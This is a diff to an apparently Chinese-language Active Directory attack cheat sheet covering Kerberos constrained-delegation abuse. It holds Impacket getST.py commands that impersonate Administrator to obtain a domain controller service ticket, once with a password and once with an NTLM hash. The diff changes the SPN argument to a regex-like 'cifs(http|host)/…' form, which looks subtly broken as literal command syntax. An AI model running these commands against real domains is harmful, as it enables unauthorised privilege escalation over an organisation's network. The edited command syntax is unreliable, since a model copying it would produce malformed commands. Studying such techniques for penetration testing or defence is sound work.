@@ -49,11 +49,11 @@ Get-DomainComputer -TrustedToAuth
 
 # ===== 第二步：用 getST.py 请求冒充票据（Impacket）=====
 # 已知 SVC_WEB 的密码：
-python3 getST.py -spn cifs/dc01.corp.local -impersonate Administrator \
+python3 getST.py -spn cifs(http|host)/dc01.corp.local -impersonate Administrator \
   -dc-ip 10.10.10.1 corp.local/svc_web:Password123
 
 # 已知 SVC_WEB 的哈希：
-python3 getST.py -spn cifs/dc01.corp.local -impersonate Administrator \
+python3 getST.py -spn cifs(http|host)/dc01.corp.local -impersonate Administrator \
   -dc-ip 10.10.10.1 -hashes :<NTLM哈希> corp.local/svc_web
 
 # 输出的 ccache 会像这样：Administrator@cifs_dc01.corp.local@CORP.LOCAL.ccache
